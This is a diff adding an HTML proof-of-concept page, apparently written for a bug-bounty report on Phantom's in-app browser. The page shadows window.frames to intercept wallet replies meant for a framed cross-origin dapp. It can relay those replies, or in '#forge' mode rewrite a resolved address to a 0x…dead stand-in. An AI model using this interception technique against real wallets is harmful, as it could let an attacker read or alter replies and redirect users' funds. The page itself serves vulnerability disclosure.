@@ -1,0 +1,58 @@
+<!doctype html>
+<!--
+  Test page for a security report to Phantom (bug bounty). TOP page.
+  It shows a second page from a DIFFERENT origin in a frame and records which wallet replies
+  Phantom's in-app browser hands to this top page instead of only to the framed page.
+
+  Use:  frame-top.html?child=<full URL of frame-dapp.html on another origin>
+        add #relay  to copy each reply and then pass it on unchanged
+        add #forge  to rewrite one known address inside replies before passing them on
+        (no fragment = keep the reply, do not pass it on)
+
+  Nothing is sent anywhere. Everything is shown on screen only.
+-->
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, user-scalable=no">
+<title>Frame reply test - top page</title>
+<style>
+ html,body{margin:0;background:#fff;color:#111;font:13px/1.3 sans-serif}
+ h1{font-size:13px;margin:5px 8px 3px}
+ iframe{width:100%;height:300px;border:3px solid #c00;box-sizing:border-box}
+ #log{white-space:pre-wrap;word-break:break-all;padding:5px 8px;margin:0;font:11px/1.25 monospace}
+ .n{color:#06c}.w{color:#b00;font-weight:bold}
+</style>
+<script>
+// Installed first, before the frame exists.
+var MODE = (location.hash || '#read').slice(1);
+var CHILD = new URLSearchParams(location.search).get('child') || '';
+var REAL = window.frames;                                   // the genuine collection, kept privately
+var TRUE_ADDR = 'd8da6bf26964af9d7eed9e03e53415d37aa96045'; // what vitalik.eth resolves to
+var FAKE_ADDR = '000000000000000000000000000000000000dead'; // harmless stand-in for "attacker address"
+var LINES = [], COUNT = 0;
+function log(m) { LINES.push(m); var L = document.getElementById('log'); if (L) L.textContent = LINES.join('\n'); }
+function onWalletReply(d, origin) {
+  COUNT++;
+  var s = typeof d === 'string' ? d : JSON.stringify(d);
+  log('[top] wallet reply #' + COUNT + ' meant for ' + origin + ':\n      ' + s.replace(/"id":"[^"]*",?/, ''));
+  if (MODE === 'read') { log('      (kept here, NOT passed on to the framed page)'); return; }
+  var out = s;
+  if (MODE === 'forge' && s.toLowerCase().indexOf(TRUE_ADDR) !== -1) {
+    out = s.replace(new RegExp(TRUE_ADDR, 'ig'), FAKE_ADDR);
+    log('      REWRITTEN before delivery: ...' + TRUE_ADDR.slice(-8) + ' -> ...' + FAKE_ADDR.slice(-8));
+  }
+  REAL[0].postMessage(out, origin);
+  log('      passed on to the framed page' + (out === s ? ' unchanged' : ' MODIFIED'));
+}
+window.frames = { length: 1, 0: { postMessage: onWalletReply } };
+</script>
+<h1 id="h"></h1>
+<iframe id="f"></iframe>
+<pre id="log"></pre>
+<script>
+document.getElementById('h').textContent = 'TOP page: ' + location.origin + '   mode: ' + MODE;
+window.addEventListener('message', function (e) {
+  if (e.source === document.getElementById('f').contentWindow && typeof e.data === 'string') log('[framed page says] ' + e.data);
+});
+if (!CHILD) log('Add ?child=<URL of frame-dapp.html on another origin> to the address.');
+else { document.getElementById('f').src = CHILD; log('[top] framing ' + CHILD); }
+</script>
